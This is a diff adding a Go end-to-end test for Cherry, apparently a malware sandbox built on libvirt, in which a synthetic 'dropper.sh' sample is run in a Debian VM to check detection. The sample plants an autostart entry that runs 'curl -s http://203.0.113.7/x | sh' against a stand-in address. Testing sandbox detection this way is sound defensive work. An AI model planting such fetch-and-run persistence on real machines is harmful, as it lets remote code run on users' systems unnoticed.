@@ -1,0 +1,395 @@
+// libvirt_test.go: the whole of Cherry, for real, as an analyst uses it.
+// The real `cherry` binary runs; it drives the system libvirtd (network,
+// domain, internal snapshot, revert, screenshots), its nftables firewall is
+// applied with `cherry firewall`, and the guest's DNS, HTTP and HTTPS go
+// through the real capture firewall, DNS recorder and MITM proxy to the
+// internet. The guest is Debian 13 in the VM Cherry itself defines.
+//
+// The analyst's steps, all through the UI API and the Screen tab:
+//  1. Create VM (/api/setup) with a cloud-init seed as the "installer ISO".
+//  2. The test swaps Cherry's blank disk for Debian's generic cloud image:
+//     the one step a person does by hand (installing the OS from the ISO).
+//  3. Start VM for install (/api/install); cloud-init runs the install
+//     command the UI shows, as the image's user. Wait for the agent.
+//  4. Log in on the VM screen (Screen tab), Save snapshot (/api/finish).
+//  5. Run a sample (/api/run reverts the snapshot), start it by typing into
+//     the Screen tab; process, autostart, file, connection, DNS, HTTP and
+//     decrypted HTTPS cards must come back, and libvirt screenshots.
+//
+// Opt-in, and it changes this machine while it runs (CHERRY_LIBVIRT_E2E=1,
+// `just e2e-libvirt`). Needs: libvirtd with this user allowed on
+// qemu:///system (the libvirt group), passwordless sudo for `cherry
+// firewall`, internet access, Chromium, ports 5006/8000/8080/8053/5901
+// free, and no existing linux-deb_cherry VM or linux-deb_network (they are
+// never touched: the test stops instead). Everything it creates is removed
+// at the end; the firewall too, unless it was in place before.
+package e2e
+
+import (
+	"archive/zip"
+	"bytes"
+	"encoding/json"
+	"fmt"
+	"image/png"
+	"io"
+	"mime/multipart"
+	"net/http"
+	"os"
+	"os/exec"
+	"path/filepath"
+	"strconv"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/chromedp/chromedp"
+
+	"github.com/anubhavg-icpl/cherry/internal/analysis"
+	"github.com/anubhavg-icpl/cherry/internal/firewall"
+	"github.com/anubhavg-icpl/cherry/internal/vm"
+)
+
+// The generic image: Debian's stock kernel, with the SATA and e1000e
+// drivers Cherry's domain XML needs (genericcloud has virtio only).
+const (
+	genericImageName   = "debian-13-generic-amd64-" + vmImageBuild + ".qcow2"
+	genericImageSHA512 = "562a4614952657a6ab8a89cda56eaf1bc85c8dfea51155184267bb6b6361eff215baf6afa2f8c2c8c2bad328ac6c30eead80664286ef4c8538368aeb7f87104f"
+	lvOS               = "linux-deb"
+	lvHostIP           = vm.DefaultIP // 192.168.222.1, `cherry firewall`'s default -net
+	lvUI               = "http://127.0.0.1:5006"
+)
+
+func TestRealCherryOnLibvirtEndToEnd(t *testing.T) {
+	if os.Getenv("CHERRY_LIBVIRT_E2E") == "" {
+		t.Skip("set CHERRY_LIBVIRT_E2E=1 to run the whole of Cherry against libvirt (changes this machine while it runs)")
+	}
+	for _, c := range []string{"virsh", "qemu-img", "xorriso", "sudo"} {
+		if _, err := exec.LookPath(c); err != nil {
+			t.Fatalf("CHERRY_LIBVIRT_E2E needs %s on PATH", c)
+		}
+	}
+	browser := findBrowser()
+	if browser == "" {
+		t.Fatal("CHERRY_LIBVIRT_E2E needs Chromium or Chrome")
+	}
+	virsh := func(args ...string) (string, error) {
+		out, err := exec.Command("virsh", append([]string{"-c", "qemu:///system", "-q"}, args...)...).CombinedOutput()
+		return string(out), err
+	}
+	domain, network := lvOS+"_cherry", lvOS+"_network"
+	if _, err := virsh("dominfo", domain); err == nil {
+		t.Fatalf("libvirt already has %s: this test never touches an existing Cherry VM", domain)
+	}
+	if _, err := virsh("net-info", network); err == nil {
+		t.Fatalf("libvirt already has %s: this test never touches an existing Cherry network", network)
+	}
+	if r, err := http.Get(lvUI + "/api/state"); err == nil {
+		r.Body.Close()
+		t.Fatal("something already serves 127.0.0.1:5006 (a running Cherry?)")
+	}
+	if out, err := exec.Command("sudo", "-n", "true").CombinedOutput(); err != nil {
+		t.Fatalf("CHERRY_LIBVIRT_E2E needs passwordless sudo for `cherry firewall`: %v %s", err, out)
+	}
+
+	// ---- a Cherry root libvirt's QEMU user can read (not under a 0700 tmp) ----
+	repo, _ := filepath.Abs("../..")
+	root, err := os.MkdirTemp("/var/tmp", "cherry-e2e-")
+	if err != nil {
+		t.Fatal(err)
+	}
+	os.Chmod(root, 0o755)
+	t.Cleanup(func() { os.RemoveAll(root) })
+	for _, f := range []string{"GeoLite2-Country.mmdb", "countries.json", "msft-public-ips.csv"} {
+		b, err := os.ReadFile(filepath.Join(repo, "db", f))
+		if err != nil {
+			t.Fatal(err)
+		}
+		os.MkdirAll(filepath.Join(root, "db"), 0o755)
+		os.WriteFile(filepath.Join(root, "db", f), b, 0o644)
+	}
+	cherry := filepath.Join(root, "cherry")
+	for _, b := range []struct {
+		out, pkg string
+		env      []string
+	}{
+		{cherry, "./cmd/cherry", nil},
+		{filepath.Join(root, "bin", "cherry-agent-linux"), "./cmd/cherry-agent", []string{"GOOS=linux", "GOARCH=amd64", "CGO_ENABLED=0"}},
+	} {
+		c := exec.Command("go", "build", "-trimpath", "-o", b.out, b.pkg)
+		c.Dir, c.Env = repo, append(os.Environ(), b.env...)
+		if out, err := c.CombinedOutput(); err != nil {
+			t.Fatalf("build %s: %v\n%s", b.pkg, err, out)
+		}
+	}
+
+	// ---- cleanup, registered before anything is created ----
+	_, stampErr := os.Stat(firewall.StampPath)
+	firewallBefore := stampErr == nil
+	t.Cleanup(func() {
+		virsh("destroy", domain)
+		virsh("undefine", domain, "--snapshots-metadata", "--nvram")
+		virsh("net-destroy", network)
+		virsh("net-undefine", network)
+		if !firewallBefore {
+			if out, err := exec.Command("sudo", "-n", cherry, "firewall", "-remove").CombinedOutput(); err != nil {
+				t.Logf("cherry firewall -remove: %v %s", err, out)
+			}
+		}
+	})
+
+	// ---- the analyst's one-time host setup: the firewall ----
+	if out, err := exec.Command("sudo", "-n", cherry, "firewall").CombinedOutput(); err != nil {
+		t.Fatalf("sudo cherry firewall: %v\n%s", err, out)
+	}
+
+	// ---- start Cherry ----
+	logf, _ := os.Create(filepath.Join(root, "cherry.log"))
+	ch := exec.Command(cherry, "-root", root)
+	ch.Env = append(os.Environ(), "CHERRY_NO_BROWSER=1")
+	ch.Stdout, ch.Stderr = logf, logf
+	if err := ch.Start(); err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { ch.Process.Signal(os.Interrupt); ch.Wait(); logf.Close() })
+	serial := ""
+	diag := func() string {
+		b, _ := os.ReadFile(filepath.Join(root, "cherry.log"))
+		if len(b) > 4000 {
+			b = b[len(b)-4000:]
+		}
+		return "cherry log:\n" + string(b) + serial
+	}
+	waitForLong(t, 30*time.Second, "Cherry's UI", func() bool {
+		r, err := http.Get(lvUI + "/api/state")
+		if err == nil {
+			r.Body.Close()
+		}
+		return err == nil && r.StatusCode == 200
+	}, diag)
+	postJSON := func(path, body string) string {
+		t.Helper()
+		r, err := http.Post(lvUI+path, "application/json", strings.NewReader(body))
+		if err != nil {
+			t.Fatalf("%s: %v", path, err)
+		}
+		defer r.Body.Close()
+		b, _ := io.ReadAll(r.Body)
+		if r.StatusCode != 200 {
+			t.Fatalf("%s: %d %s\n%s", path, r.StatusCode, b, diag())
+		}
+		return string(b)
+	}
+
+	// ---- 1. Create VM, with the cloud-init seed as the installer ISO ----
+	install := vm.InstallCommand(lvOS, lvHostIP)
+	runcmd, _ := json.Marshal([][]string{{"su", "-", vmUser, "-c", install}})
+	seedDir := filepath.Join(root, "seed")
+	os.MkdirAll(seedDir, 0o755)
+	os.WriteFile(filepath.Join(seedDir, "user-data"), []byte("#cloud-config\npassword: "+vmPassword+
+		"\nchpasswd: {expire: false}\nruncmd: "+string(runcmd)+"\n"), 0o644)
+	os.WriteFile(filepath.Join(seedDir, "meta-data"), []byte("instance-id: cherry-e2e\nlocal-hostname: cherry-e2e\n"), 0o644)
+	seedISO := filepath.Join(root, "seed.iso")
+	if out, err := exec.Command("xorriso", "-as", "mkisofs", "-quiet", "-o", seedISO, "-V", "cidata", "-J", "-r", seedDir).CombinedOutput(); err != nil {
+		t.Fatalf("xorriso: %v\n%s", err, out)
+	}
+	t.Log("setup: " + postJSON("/api/setup", `{"os":"`+lvOS+`","iso":"`+seedISO+`","ip":"`+lvHostIP+`"}`))
+
+	// ---- 2. "Install the OS": Debian's generic image onto Cherry's disk ----
+	// Cherry's Stop is for sample runs; the OS install is the analyst's own
+	// business, so the VM is powered off from outside, like shutting it down.
+	if out, err := virsh("destroy", domain); err != nil {
+		t.Fatalf("virsh destroy: %v %s", err, out)
+	}
+	disk := filepath.Join(root, "disks", lvOS+".qcow2")
+	var info struct {
+		VirtualSize int64 `json:"virtual-size"`
+	}
+	out, err := exec.Command("qemu-img", "info", "--output=json", disk).Output()
+	if err != nil || json.Unmarshal(out, &info) != nil || info.VirtualSize == 0 {
+		t.Fatalf("qemu-img info %s: %v %s", disk, err, out)
+	}
+	img := cachedImage(t, genericImageName, genericImageSHA512)
+	tmp := disk + ".new"
+	for _, args := range [][]string{
+		{"convert", "-O", "qcow2", img, tmp},
+		{"resize", "-q", tmp, strconv.FormatInt(info.VirtualSize, 10)},
+	} {
+		if out, err := exec.Command("qemu-img", args...).CombinedOutput(); err != nil {
+			t.Fatalf("qemu-img %v: %v\n%s", args, err, out)
+		}
+	}
+	if err := os.Rename(tmp, disk); err != nil {
+		t.Fatal(err)
+	}
+
+	// ---- 3. Start VM for install; cloud-init runs the shown command ----
+	t.Log("install: " + postJSON("/api/install", `{"os":"`+lvOS+`"}`))
+	var state struct {
+		Running  bool       `json:"running"`
+		Session  string     `json:"session"`
+		LastSeen *time.Time `json:"last_seen"`
+	}
+	getState := func() {
+		r, err := http.Get(lvUI + "/api/state")
+		if err != nil {
+			return
+		}
+		defer r.Body.Close()
+		json.NewDecoder(r.Body).Decode(&state)
+	}
+	waitForLong(t, 8*time.Minute, "the installed agent to reach Cherry", func() bool { getState(); return state.LastSeen != nil }, diag)
+
+	// ---- 4. Log in on the VM screen, then Save snapshot ----
+	actx, acancel := chromedp.NewExecAllocator(t.Context(), append(chromedp.DefaultExecAllocatorOptions[:],
+		chromedp.ExecPath(browser), chromedp.UserDataDir(t.TempDir()), chromedp.WindowSize(1400, 1000))...)
+	defer acancel()
+	bctx, bcancel := chromedp.NewContext(actx, chromedp.WithLogf(t.Logf))
+	defer bcancel()
+	artifacts := os.Getenv("CHERRY_E2E_ARTIFACTS")
+	shot := func(name string) {
+		if artifacts == "" {
+			return
+		}
+		if buf, err := chromedp.Run(bctx, chromedp.Screenshot(chromedp.ID("vnc"))); err == nil {
+			os.MkdirAll(artifacts, 0o755)
+			os.WriteFile(filepath.Join(artifacts, name+".png"), buf, 0o644)
+		}
+	}
+	connected := `document.getElementById("vnc-status").textContent === "Connected: QEMU (` + domain + `)"`
+	screen := func() {
+		t.Helper()
+		if err := chromedp.Do(bctx, chromedp.Navigate(lvUI), chromedp.Click(chromedp.CSS(`[data-tab="screen"]`)),
+			chromedp.Poll[chromedp.Void](connected, chromedp.WithPollingTimeout(30*time.Second))); err != nil {
+			t.Fatalf("Screen tab: %v\n%s", err, diag())
+		}
+	}
+	typeLine := func(s string, settle time.Duration) {
+		t.Helper()
+		if err := chromedp.Do(bctx, chromedp.SendKeys(chromedp.ID("vnc"), s+"\r")); err != nil {
+			t.Fatalf("type %q: %v", s, err)
+		}
+		time.Sleep(settle)
+	}
+	screen()
+	typeLine("", 2*time.Second)
+	typeLine(vmUser, 2*time.Second)
+	typeLine(vmPassword, 5*time.Second)
+	shot("libvirt-1-logged-in")
+	postJSON("/api/finish", `{"os":"`+lvOS+`"}`)
+
+	// ---- 5. Run a sample ----
+	marker := "cherrye2e" + strconv.Itoa(int(time.Now().Unix()%100000))
+	autostart := "/home/" + vmUser + "/.config/autostart/updater.desktop"
+	desktopEntry := "[Desktop Entry]\nType=Application\nName=updater\nExec=/bin/sh -c 'curl -s http://203.0.113.7/x | sh'\n"
+	py := "import socket, time, urllib.request\n" +
+		"socket.getaddrinfo('example.com', 80)\n" +
+		"for u in ('http://example.com/cherry-http', 'https://example.com/cherry-https'):\n" +
+		"    try: urllib.request.urlopen(u, timeout=20).read()\n" +
+		"    except Exception as e: print(u, e)\n" +
+		"s = socket.create_connection(('example.com', 80))\n" +
+		"time.sleep(600)\n"
+	script := "#!/bin/sh\nmkdir -p \"$HOME/.config/autostart\"\n" +
+		"printf '%s' \"" + desktopEntry + "\" > \"$HOME/.config/autostart/updater.desktop\"\n" +
+		"exec python3 - \"$1\" <<'EOF'\n" + py + "EOF\n"
+	var zb bytes.Buffer
+	zw := zip.NewWriter(&zb)
+	w, _ := zw.Create("dropper.sh")
+	w.Write([]byte(script))
+	zw.Close()
+	var mp bytes.Buffer
+	mw := multipart.NewWriter(&mp)
+	mw.WriteField("os", lvOS)
+	mw.WriteField("duration", "0")
+	fw, _ := mw.CreateFormFile("sample", "sample.zip")
+	fw.Write(zb.Bytes())
+	mw.Close()
+	var run struct{ Session string }
+	decode(t, must(http.Post(lvUI+"/api/run", mw.FormDataContentType(), &mp)), &run)
+	if run.Session == "" {
+		t.Fatalf("no session\n%s", diag())
+	}
+	var v analysis.View
+	view := func() bool {
+		r, err := http.Get(lvUI + "/api/sessions/" + run.Session + "/view")
+		if err != nil {
+			return false
+		}
+		defer r.Body.Close()
+		v = analysis.View{}
+		return json.NewDecoder(r.Body).Decode(&v) == nil
+	}
+	// The revert restarted the VM's display: reconnect, and wait for the
+	// agent's first tree (the restored console is still logged in).
+	waitForLong(t, 90*time.Second, "the agent's session start", func() bool { return view() && len(v.Tree) > 0 }, diag)
+	screen()
+	time.Sleep(6 * time.Second) // the file scanner's baseline
+	typeLine("sh Desktop/temp/dropper.sh "+marker, 3*time.Second)
+	shot("libvirt-2-sample-started")
+
+	field := func(c analysis.Card, k string) string {
+		for _, f := range c.Detail {
+			if f.Key == k {
+				return f.Value
+			}
+		}
+		return ""
+	}
+	has := func(cards []analysis.Card, pred func(analysis.Card) bool) *analysis.Card {
+		for i := range cards {
+			if pred(cards[i]) {
+				return &cards[i]
+			}
+		}
+		return nil
+	}
+	checks := map[string]func() bool{
+		"process": func() bool {
+			return has(v.Proc, func(c analysis.Card) bool { return strings.Contains(c.Summary, marker) }) != nil
+		},
+		"autostart": func() bool {
+			return has(v.Reg, func(c analysis.Card) bool { return field(c, "File") == autostart }) != nil
+		},
+		"dropped file": func() bool {
+			return has(v.File, func(c analysis.Card) bool { return field(c, "Path") == autostart && c.Download != "" }) != nil
+		},
+		"connection": func() bool {
+			return has(v.Net, func(c analysis.Card) bool { return strings.Contains(c.Summary, "RemotePort: 80\n") }) != nil
+		},
+		"DNS lookup": func() bool {
+			return has(v.DNS, func(c analysis.Card) bool { return strings.TrimSuffix(field(c, "Name"), ".") == "example.com" }) != nil
+		},
+		"HTTP request": func() bool {
+			return has(v.HTTP, func(c analysis.Card) bool { return strings.Contains(c.Summary, "http://example.com/cherry-http") }) != nil
+		},
+		"HTTPS request": func() bool {
+			return has(v.HTTP, func(c analysis.Card) bool { return strings.Contains(c.Summary, "https://example.com/cherry-https") }) != nil
+		},
+	}
+	missing := func() []string {
+		var m []string
+		for name, ok := range checks {
+			if !ok() {
+				m = append(m, name)
+			}
+		}
+		return m
+	}
+	waitForLong(t, 2*time.Minute, "every card", func() bool { return view() && len(missing()) == 0 }, func() string {
+		shot("libvirt-3-timeout")
+		return fmt.Sprintf("missing %v; %d proc %d reg %d file %d net %d dns %d http cards\n%s",
+			missing(), len(v.Proc), len(v.Reg), len(v.File), len(v.Net), len(v.DNS), len(v.HTTP), diag())
+	})
+	if v.Verdict.Level != "malicious" && v.Verdict.Level != "suspicious" {
+		t.Errorf("verdict %+v", v.Verdict)
+	}
+	// libvirt screenshots of the running VM (every 3 s), served as PNG.
+	r := must(http.Get(lvUI + "/api/sessions/" + run.Session + "/screenshot"))
+	defer r.Body.Close()
+	if cfg, err := png.DecodeConfig(r.Body); err != nil || cfg.Width < 640 {
+		t.Errorf("screenshot: %d %v %+v\n%s", r.StatusCode, err, cfg, diag())
+	}
+	shot("libvirt-3-done")
+	t.Logf("real Cherry on libvirt: %d process, %d autostart, %d file, %d connection, %d DNS, %d HTTP cards; verdict %s",
+		len(v.Proc), len(v.Reg), len(v.File), len(v.Net), len(v.DNS), len(v.HTTP), v.Verdict.Level)
+	postJSON("/api/stop", `{"os":"`+lvOS+`"}`)
+}
